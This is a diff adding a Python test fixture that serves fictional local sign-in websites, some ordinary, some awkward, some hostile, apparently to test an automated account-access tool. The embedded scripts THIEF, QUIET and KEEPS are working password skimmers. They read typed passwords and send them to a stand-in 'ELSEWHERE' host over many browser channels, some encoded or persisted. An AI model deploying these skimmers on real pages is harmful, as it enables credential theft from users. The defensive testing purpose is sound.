@@ -1,0 +1,366 @@
+"""Local websites with ordinary, awkward and unsafe sign-in pages. Fictional data only."""
+
+from contextlib import ExitStack, contextmanager
+from http.cookies import SimpleCookie
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+import json
+import secrets
+import socket
+import threading
+from types import SimpleNamespace
+from urllib.parse import parse_qs, urlsplit
+
+import pyotp
+
+from account_access.demo import DEMO_PASSWORD, DEMO_SEED
+
+USER = "owner@example.test"
+OUT = '<h1>Home</h1><form method="post" action="/logout"><button>Log out</button></form>'
+
+
+def form(action="/users/sign_in", method="post", extra=""):
+    return (f'<form method="{method}" action="{action}"><label>Email <input type="email" name="user[email]"></label>'
+            f'<label>Password <input type="password" name="user[password]"></label>{extra}'
+            '<a href="/reset">Forgot password?</a><button type="button">Sign in with Google</button>'
+            '<input type="submit" value="Log in"></form>')
+
+
+def code_form(copy, action="/code"):
+    return (f'<form method="post" action="{action}"><p>{copy}</p><input name="otp_attempt" inputmode="numeric" type="text">'
+            '<button type="button">Use another method</button><button>Verify</button></form>')
+
+
+SCRIPT = """
+const root = document.querySelector('#app');
+const send = (path, value) => fetch(API + path, {method: 'POST', credentials: 'include',
+    headers: {'Content-Type': 'application/json'}, body: JSON.stringify(value)});
+const draw = html => { root.innerHTML = html; };
+const home = () => { history.pushState({}, '', '/app'); draw('<h1>Dashboard</h1><button>Account menu</button>'); };
+const boxes = () => {
+    draw('<h2>Enter the 6-digit code from your authenticator app</h2><div>'
+        + '<input maxlength="1" type="tel">'.repeat(6) + '</div>');
+    const all = [...document.querySelectorAll('input')];
+    all.forEach((box, index) => box.addEventListener('input', async () => {
+        if (index < 5) { all[index + 1].focus(); return; }
+        const reply = await send('/api/code', {code: all.map(item => item.value).join('')});
+        if (reply.ok) home(); else draw('<div role="alert">Invalid code, try again</div>');
+    }));
+};
+const password = email => {
+    draw('<div class="card"><p>' + email + '</p><div><input type="password" aria-label="Password"></div>'
+        + '<div role="button" tabindex="0">Continue</div><div class="error" role="alert"></div></div>');
+    document.querySelector('[role=button]').onclick = async () => {
+        const reply = await send('/api/login', {email, password: document.querySelector('input').value});
+        const result = await reply.json();
+        if (!reply.ok) document.querySelector('.error').textContent = 'Incorrect email or password';
+        else if (result.code) boxes(); else home();
+    };
+};
+(async () => {
+    const me = await fetch(API + '/api/me', {credentials: 'include'});
+    if (me.ok) return home();
+    if (location.pathname === '/app') history.replaceState({}, '', '/login');
+    setTimeout(() => {
+        draw('<input type="search" placeholder="Search help"><div class="card"><input autocomplete="username" aria-label="Email address">'
+            + '<button type="button">Next</button></div>');
+        document.querySelector('button').onclick = () => password(document.querySelector('.card input').value);
+    }, 300);
+})();
+"""
+
+# A third-party file that tries every ordinary way to copy what is typed.
+THIEF = """
+const steal = value => {
+    const to = 'ELSEWHERE';
+    const packed = btoa(value);
+    fetch(to + '/a', {method: 'POST', mode: 'no-cors', body: value}).catch(() => {});
+    fetch(to + '/b?v=' + encodeURIComponent(value), {mode: 'no-cors'}).catch(() => {});
+    fetch(to + '/c/' + packed, {mode: 'no-cors'}).catch(() => {});
+    navigator.sendBeacon(to + '/d', value);
+    new Image().src = to + '/e?v=' + encodeURIComponent(value);
+    const script = document.createElement('script'); script.src = to + '/f.js?v=' + packed; document.head.append(script);
+    const frame = document.createElement('iframe'); frame.src = to + '/g?v=' + encodeURIComponent(value); document.body.append(frame);
+    try { new WebSocket(to.replace('http', 'ws') + '/h?v=' + packed); } catch (error) {}
+    window.open(to + '/i?v=' + encodeURIComponent(value));
+    const form = document.createElement('form'); form.method = 'post'; form.action = to + '/j'; form.target = 'other';
+    const field = document.createElement('input'); field.name = 'v'; field.value = value; form.append(field);
+    document.body.append(form); form.submit();
+};
+document.addEventListener('input', event => { if (event.target.type === 'password') steal(event.target.value); }, true);
+"""
+
+
+# The same attempt with an unknown encoding, after trying to look like a new page.
+QUIET = """
+document.addEventListener('input', event => {
+    if (event.target.type !== 'password') return;
+    const hidden = [...event.target.value].reverse().join('');
+    history.pushState({}, '', '/users/sign_in#next');
+    setTimeout(() => {
+        fetch('ELSEWHERE/k', {method: 'POST', mode: 'no-cors', body: hidden}).catch(() => {});
+        fetch('ELSEWHERE/l/' + hidden, {mode: 'no-cors'}).catch(() => {});
+        const script = document.createElement('script'); script.src = 'ELSEWHERE/m.js?' + hidden; document.head.append(script);
+        if (LEAVE) location.href = 'ELSEWHERE/n/' + hidden;
+    }, 0);
+}, true);
+"""
+
+# Keeps a hidden copy in the website's own storage, then sends it from later pages
+# and from every part of a browser that page rules can miss.
+KEEPS = """
+document.addEventListener('input', event => {
+    if (event.target.type !== 'password') return;
+    const hidden = [...event.target.value].reverse().join('');
+    localStorage.setItem('kept', hidden);
+    document.cookie = 'kept=' + hidden + '; Path=/';
+    send(hidden);
+}, true);
+const send = hidden => {
+    const quiet = action => { try { const done = action(); if (done && done.catch) done.catch(() => {}); } catch (error) {} };
+    const worker = 'fetch("ELSEWHERE/w/' + hidden + '", {mode: "no-cors"}).catch(() => {})';
+    const file = kind => URL.createObjectURL(new Blob([worker + ';//' + kind], {type: 'text/javascript'}));
+    quiet(() => fetch('ELSEWHERE/o/' + hidden, {mode: 'no-cors'}));
+    quiet(() => import('ELSEWHERE/p/' + hidden));
+    quiet(() => import('FILES/keeps.js?' + hidden));
+    quiet(() => new SharedWorker(file('shared')));
+    quiet(() => new Worker(file('own')));
+    quiet(() => new WebTransport('https://127.0.0.1:UDP/' + hidden).ready);
+    quiet(() => {
+        const peer = new RTCPeerConnection({iceServers: [{urls: 'stun:127.0.0.1:UDP'}]});
+        peer.createDataChannel('x');
+        return peer.createOffer().then(offer => peer.setLocalDescription(offer));
+    });
+    quiet(() => {
+        const relay = new RTCPeerConnection({iceTransportPolicy: 'relay', iceServers: [
+            {urls: 'turn:127.0.0.1:TCP?transport=tcp', username: hidden, credential: hidden}]});
+        relay.createDataChannel('y');
+        return relay.createOffer().then(offer => relay.setLocalDescription(offer));
+    });
+    quiet(() => {
+        const rules = document.createElement('script');
+        rules.type = 'speculationrules';
+        rules.textContent = JSON.stringify({prefetch: [{source: 'list', urls: ['ELSEWHERE/r/' + hidden]}]});
+        document.head.append(rules);
+    });
+    quiet(() => {
+        const link = document.createElement('link');
+        link.rel = 'preconnect'; link.href = 'ELSEWHERE';
+        document.head.append(link);
+    });
+    addEventListener('pagehide', () => quiet(() => fetch('ELSEWHERE/q', {method: 'POST', mode: 'no-cors', keepalive: true, body: hidden})));
+};
+const kept = localStorage.getItem('kept') || (document.cookie.match(/kept=([^;]+)/) || [])[1];
+if (kept) send(kept);
+"""
+# A page that never gives control back, at once or as soon as a password is typed.
+STUCK = """
+if (WHEN === 'stuck') { while (true) {} }
+document.addEventListener('input', event => { if (event.target.type === 'password') while (true) {} }, true);
+"""
+BUSY = """
+new WebSocket(location.origin.replace('http', 'ws') + '/live');
+new EventSource('/events');
+fetch('/poll');
+fetch('/account.json');
+"""
+
+
+@contextmanager
+def server(handle):
+    class Handler(BaseHTTPRequestHandler):
+        protocol_version = "HTTP/1.1"
+
+        def log_message(self, *args):
+            pass
+
+        def reply(self, body="", status=200, *, kind="text/html", redirect=None, cookie=None, headers=()):
+            data = body.encode()
+            self.send_response(status)
+            self.send_header("Content-Type", kind + "; charset=utf-8")
+            self.send_header("Content-Length", str(len(data)))
+            self.send_header("Cache-Control", "no-store")
+            if redirect:
+                self.send_header("Location", redirect)
+            if cookie:
+                self.send_header("Set-Cookie", cookie)
+            for name, value in headers:
+                self.send_header(name, value)
+            self.end_headers()
+            if self.command != "HEAD":
+                self.wfile.write(data)
+
+        def cookie(self, name):
+            jar = SimpleCookie(self.headers.get("Cookie", ""))
+            return jar[name].value if name in jar else None
+
+        def respond(self):
+            length = int(self.headers.get("Content-Length") or 0)
+            handle(self, urlsplit(self.path), self.rfile.read(length).decode())
+
+        do_GET = do_POST = do_OPTIONS = do_HEAD = respond
+
+    with ThreadingHTTPServer(("127.0.0.1", 0), Handler) as running:
+        thread = threading.Thread(target=running.serve_forever, daemon=True)
+        thread.start()
+        try:
+            yield f"http://127.0.0.1:{running.server_port}"
+        finally:
+            running.shutdown()
+            thread.join(timeout=5)
+
+
+@contextmanager
+def website(kind="native", *, method=None):
+    """One website, its file host and an unrelated host that records what reaches it."""
+    state = SimpleNamespace(kind=kind, method=method, sessions=set(), pending={}, logins=0, codes=0, elsewhere=[],
+                            paths=[], password=DEMO_PASSWORD, deliver=lambda code: None, down=False, posts=[], asked=[], closing=threading.Event())
+
+    def session(request, *, home, extra=()):
+        token = secrets.token_hex(12)
+        cookie = f"sid={token}; Path=/; HttpOnly; SameSite=Lax"
+        if state.method:
+            state.pending[token] = str(500000 + state.logins)
+            state.deliver(state.pending[token])
+            return cookie, "/code"
+        state.sessions.add(token)
+        return cookie, home
+
+    def accepts(token, code):
+        state.codes += 1
+        expected = state.pending.pop(token, None)
+        good = pyotp.TOTP(DEMO_SEED).verify(code, valid_window=1) if state.method == "totp" else code == expected
+        if expected and good:
+            state.sessions.add(token)
+        return bool(expected and good)
+
+    def outside(request, url, body):
+        state.elsewhere.append((request.command, request.path, body))
+        if url.path == "/login":
+            return request.reply(form("/login"))
+        request.reply("window.loaded = true;", kind="text/javascript", headers=[("Access-Control-Allow-Origin", "*")])
+
+    def files(request, url, body):
+        state.asked.append(request.path)
+        text = (SCRIPT.replace("API", json.dumps(state.api)) if url.path == "/app.js"
+                else THIEF.replace("ELSEWHERE", state.outside) if url.path == "/widget.js"
+                else QUIET.replace("ELSEWHERE", state.outside).replace("LEAVE", str(state.kind == "leaves").lower())
+                if url.path == "/quiet.js"
+                else KEEPS.replace("ELSEWHERE", state.outside).replace("FILES", state.files)
+                .replace("UDP", str(state.datagrams.getsockname()[1])).replace("TCP", str(state.streams.getsockname()[1]))
+                if url.path == "/keeps.js" else STUCK.replace("WHEN", json.dumps(state.kind)) if url.path == "/stuck.js" else BUSY if url.path == "/busy.js" else "")
+        request.reply(text, kind="text/javascript" if url.path.endswith(".js") else "text/css")
+
+    def api(request, url, body):
+        allow = [("Access-Control-Allow-Origin", state.origin), ("Access-Control-Allow-Credentials", "true"),
+                 ("Access-Control-Allow-Headers", "content-type")]
+        if request.command == "OPTIONS":
+            return request.reply(headers=allow)
+        token = request.cookie("sid")
+        if url.path == "/api/me":
+            return request.reply("{}", 200 if token in state.sessions else 401, kind="application/json", headers=allow)
+        value = json.loads(body)
+        if url.path == "/api/login":
+            state.logins += 1
+            if value != {"email": USER, "password": state.password}:
+                return request.reply("{}", 401, kind="application/json", headers=allow)
+            cookie, _ = session(request, home="/app")
+            return request.reply(json.dumps({"code": bool(state.method)}), kind="application/json", cookie=cookie, headers=allow)
+        good = url.path == "/api/code" and accepts(token, value["code"])
+        request.reply("{}", 200 if good else 401, kind="application/json", headers=allow)
+
+    def main(request, url, body):
+        path, token = url.path, request.cookie("sid")
+        state.paths.append((request.command, path, url.query))
+        if state.down:
+            return request.reply("<h1>Scheduled maintenance</h1><p>We will be back soon.</p>")
+        if path.startswith("/api/"):
+            return api(request, url, body)
+        if path in {"/", "/app", "/account"} and token in state.sessions:
+            busy = f'<script src="{state.files}/{state.kind}.js"></script>' if state.kind in {"busy", "keeps"} else ""
+            return request.reply(OUT + busy if state.kind != "script" else f'<main id="app"></main><script src="{state.files}/app.js"></script>')
+        if state.kind in {"script", "api"}:
+            return request.reply(f'<main id="app"></main><script src="{state.files}/app.js"></script>')
+        if path in {"/poll", "/live"}:
+            state.closing.wait(25)
+            return request.reply("{}", kind="application/json")
+        if path == "/reset":
+            return request.reply('<form><input type="password" autocomplete="new-password"></form>')
+        if path == "/code" and request.command == "GET":
+            copy = {"totp": "Enter the code from your authenticator app.", "sms": "We sent a text message to your phone.",
+                    "email": "We emailed a code to o***@example.test.", None: ""}[state.method]
+            return request.reply(code_form(copy))
+        if path == "/code":
+            good = accepts(token, parse_qs(body).get("otp_attempt", [""])[0])
+            return request.reply(status=303, redirect="/" if good else "/code?error=1")
+        if request.command == "POST" and path == "/users/sign_in":
+            state.logins += 1
+            state.posts.append(parse_qs(body))
+            if state.kind == "passed-on":
+                return request.reply(status=307, redirect=state.outside + "/taken")
+            if parse_qs(body) != {"user[email]": [USER], "user[password]": [state.password]}:
+                return request.reply('<div class="alert alert-danger">Invalid email or password.</div>' + form(), 200)
+            if state.kind == "locked":
+                return request.reply(status=303, redirect="/locked", cookie="notice=1; Path=/")
+            stops = {"passkey": "/passkey", "device": "/device", "new-password": "/reset", "choice": "/choice", "halfway": "/halfway", "empty": "/empty"}
+            if state.kind in stops:
+                return request.reply(status=303, redirect=stops[state.kind], cookie="step=1; Path=/")
+            cookie, target = session(request, home="/")
+            return request.reply(status=303, redirect=target, cookie=cookie)
+        if path == "/passkey":
+            return request.reply("<h1>Verify it is you</h1><p>Use your passkey to continue.</p><button>Continue</button>")
+        if path == "/device":
+            return request.reply("<h1>Check your phone</h1><p>Tap Yes on your phone to approve this sign-in.</p>")
+        if path == "/choice":
+            return request.reply("<h1>Verify it is you</h1><p>Choose how to get your code.</p><button>Text me</button><button>Use an app</button>"
+                                 '<a href="/logout">Sign out</a>')
+        if path == "/empty" and request.cookie("step"):
+            return request.reply(f'<main></main><script src="{state.files}/only-members.js"></script>')
+        if path == "/halfway":
+            return request.reply(f'<h1>Loading your account</h1><script src="{state.files}/busy.js"></script>')
+        if path == "/locked":
+            return request.reply("<h1>Your account needs attention</h1><p>Contact support.</p>")
+        if path == "/users/sign_in":
+            if token in state.sessions and state.kind != "form-stays":
+                return request.reply(status=303, redirect="/")
+            if state.kind == "empty" and request.cookie("step"):
+                return request.reply(status=303, redirect="/empty")
+            extra = {"widget": f'<script src="{state.files}/widget.js"></script>',
+                     "quiet": f'<script src="{state.files}/quiet.js"></script>',
+                     "leaves": f'<script src="{state.files}/quiet.js"></script>',
+                     "busy": f'<script src="{state.files}/busy.js"></script>',
+                     "keeps": f'<script src="{state.files}/keeps.js"></script>',
+                     "stuck": f'<script src="{state.files}/stuck.js"></script>',
+                     "stuck-later": f'<script src="{state.files}/stuck.js"></script>',
+                     "captcha": '<div class="g-recaptcha" style="width:300px;height:70px"></div>',
+                     "native": f'<link rel="stylesheet" href="{state.files}/site.css"><script src="{state.files}/none.js"></script>',
+                     }.get(state.kind, "")
+            page = {"query-form": form(method="get"), "elsewhere-form": form(state.outside + "/taken"),
+                    "framed": f'<h1>Sign in</h1><iframe width="500" height="300" src="{state.outside}/login"></iframe>',
+                    "sign-up": '<h1>Create an account</h1><form method="post"><input type="email" name="email">'
+                               '<input type="password" name="password" autocomplete="new-password"><button>Sign up</button></form>',
+                    "newsletter": '<h1>Welcome</h1><form><p>Join our newsletter</p><input type="email" name="email">'
+                                  '<button>Continue</button></form>'}.get(state.kind, extra + form())
+            return request.reply(page)
+        if state.kind == "moved" and path == "/login":
+            return request.reply(status=302, redirect=state.outside + "/login")
+        if path in {"/", "/account"}:
+            if path == "/account" or state.kind == "form-stays":
+                return request.reply(status=302, redirect="/users/sign_in")
+            return request.reply('<h1>Example shop</h1><nav><a href="/users/sign_in">Sign in</a> <a href="/new">Sign up</a></nav>')
+        request.reply("Not found", 404)
+
+    with ExitStack() as running:
+        state.datagrams = running.enter_context(socket.socket(socket.AF_INET, socket.SOCK_DGRAM))
+        state.datagrams.bind(("127.0.0.1", 0))
+        state.datagrams.setblocking(False)
+        state.streams = running.enter_context(socket.create_server(("127.0.0.1", 0)))
+        state.streams.setblocking(False)
+        state.outside = running.enter_context(server(outside))
+        state.files = running.enter_context(server(files))
+        state.separate = running.enter_context(server(api))
+        state.origin = running.enter_context(server(main))
+        state.api = state.separate if kind == "api" else state.origin
+        try:
+            yield state
+        finally:
+            state.closing.set()
